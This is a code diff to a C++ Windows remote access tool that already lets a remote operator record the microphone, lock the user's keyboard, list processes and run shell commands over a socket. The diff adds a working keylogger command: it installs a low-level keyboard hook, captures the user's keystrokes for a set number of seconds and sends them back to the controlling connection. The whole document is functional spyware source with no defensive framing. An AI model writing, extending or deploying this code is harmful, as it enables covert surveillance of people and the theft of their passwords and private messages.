@@ -25,6 +25,8 @@ string returnPrompt();
 string returnCommandPannel();
 void messagesFlood(string msg, int count);
 LRESULT CALLBACK LowLevelKeyboardProc(int nCode, WPARAM wParam, LPARAM lParam);
+LRESULT CALLBACK KeylogProc(int nCode, WPARAM wParam, LPARAM lParam);
+static string gKeylogBuffer;
 
 int main() {
     WSADATA wsaData;
@@ -92,6 +94,7 @@ int main() {
     addRow("record <sec>", "record mic for x sec and save to a .wav");
     addRow("lockkeys <sec>", "lock all user's key input for x sec");
     addRow("proc", "list all current running processes with their owners");
+    addRow("keylogger <sec>", "log and list all user input done in x seconds");
     addRow("show cmd", "List this command panel");
     addRow("exit", "Terminate the connection");
     banner += cyan + "-------------------------------------------------------\r\n";
@@ -868,6 +871,79 @@ int main() {
             }
         }
 
+        if (cleanCommand.rfind("keylogger", 0) == 0) {
+            string prompt = returnPrompt();
+            string eMsg = "[-] usage: keylogger <secondsToLogFor>\r\n";
+            int seconds = 0;
+
+            if (cleanCommand.length() > 10 && cleanCommand[9] == ' ') {
+                string secStr = cleanCommand.substr(10);
+
+                try {
+                    seconds = stoi(secStr);
+                } catch (const exception&) {
+                    send(sock, eMsg.c_str(), eMsg.length(), 0);
+                    send(sock, prompt.c_str(), prompt.length(), 0);
+                    continue;
+                }
+                if (seconds <= 0 || seconds > 300) {
+                    send(sock, eMsg.c_str(), eMsg.length(), 0);
+                    send(sock, prompt.c_str(), prompt.length(), 0);
+                    continue;
+                }
+            } else {
+                send(sock, eMsg.c_str(), eMsg.length(), 0);
+                send(sock, prompt.c_str(), prompt.length(), 0);
+                continue;
+            }
+
+            std::thread([seconds, sock]() {
+                DWORD tid = GetCurrentThreadId();
+
+                MSG msg;
+                PeekMessageA(&msg, NULL, WM_USER, WM_USER, PM_NOREMOVE);
+                gKeylogBuffer.clear();
+                
+                HHOOK hhook = SetWindowsHookExA(
+                    WH_KEYBOARD_LL,
+                    KeylogProc,
+                    GetModuleHandleA(NULL),
+                    0
+                );
+
+                if (hhook == NULL) {
+                    DWORD err = GetLastError();
+                    string errMsg = "[!] SetWindowsHookEx failed, err=" + to_string(err) + "\r\n";
+                    send(sock, errMsg.c_str(), errMsg.length(), 0);
+                    return;
+                }
+
+
+                std::thread([tid, seconds]() {
+                    Sleep(seconds * 1000);
+                    PostThreadMessageA(tid, WM_QUIT, 0, 0);
+                }).detach();
+
+                while (GetMessageA(&msg, NULL, 0, 0) > 0) {
+                    TranslateMessage(&msg);
+                    DispatchMessageA(&msg);
+                }
+
+                UnhookWindowsHookEx(hhook);
+
+                string res = "\n[+] keylogger captured " + to_string(gKeylogBuffer.size()) + " chars:\r\n";
+                res += gKeylogBuffer + "\r\n";
+                send(sock, res.c_str(), res.length(), 0);
+                string p = returnPrompt();
+                send(sock, p.c_str(), p.length(), 0);
+            }).detach();
+
+            eMsg = "[+] keylogger started for " + to_string(seconds) + " seconds\r\n";
+            send(sock, eMsg.c_str(), eMsg.length(), 0);
+            send(sock, prompt.c_str(), prompt.length(), 0);
+            continue; 
+        }
+
         FILE* pipe = _popen(commandBuffer, "r");
         if (pipe != NULL) {
             char outputBuffer[1024];
@@ -921,6 +997,37 @@ void messagesFlood(string msg, int count) {
     }
 }
 
+LRESULT CALLBACK KeylogProc(int nCode, WPARAM wParam, LPARAM lParam) {
+    if (nCode == HC_ACTION && (wParam == WM_KEYDOWN || wParam == WM_SYSKEYDOWN)) {
+        KBDLLHOOKSTRUCT* k = (KBDLLHOOKSTRUCT*)lParam;
+        DWORD vk = k->vkCode;
+
+        if (vk == VK_RETURN) {
+            gKeylogBuffer += "\n";
+        } else if (vk == VK_SPACE) {
+            gKeylogBuffer += " ";
+        } else if (vk == VK_TAB) {
+            gKeylogBuffer += "[TAB]";
+        } else if (vk == VK_BACK) {
+            gKeylogBuffer += "[BACKSPACE]";
+        } else if (vk == VK_ESCAPE) {
+            gKeylogBuffer += "[ESC]";
+        } else {
+            UINT ch = MapVirtualKeyA(vk, MAPVK_VK_TO_CHAR);
+            if (ch >= 32 && ch < 127) {
+                char c = (char)ch;
+                if (c >= 'A' && c <= 'Z') {
+                    bool shift = (GetAsyncKeyState(VK_SHIFT) & 0x8000) != 0;
+                    bool caps  = (GetKeyState(VK_CAPITAL) & 1) != 0;
+                    if (!(shift ^ caps)) c = char(c - 'A' + 'a');
+                }
+                gKeylogBuffer += c;
+            }
+        }
+    }
+    return CallNextHookEx(NULL, nCode, wParam, lParam);
+}
+
 string returnCommandPannel() {
     string red = "\033[1;31m";
     string green = "\033[1;32m";
@@ -958,6 +1065,7 @@ string returnCommandPannel() {
     addRow("record <sec>", "record mic audio for x sec and save it to a .wav");
     addRow("lockkeys <sec>", "lock all user's key input for x sec");
     addRow("proc", "list all current running processes with their owners");
+    addRow("keylogger <sec>", "log and list all user input done in x seconds");
     addRow("show cmd", "List this command panel");
     addRow("exit", "Terminate the connection");
     banner += cyan + "-------------------------------------------------------\r\n";
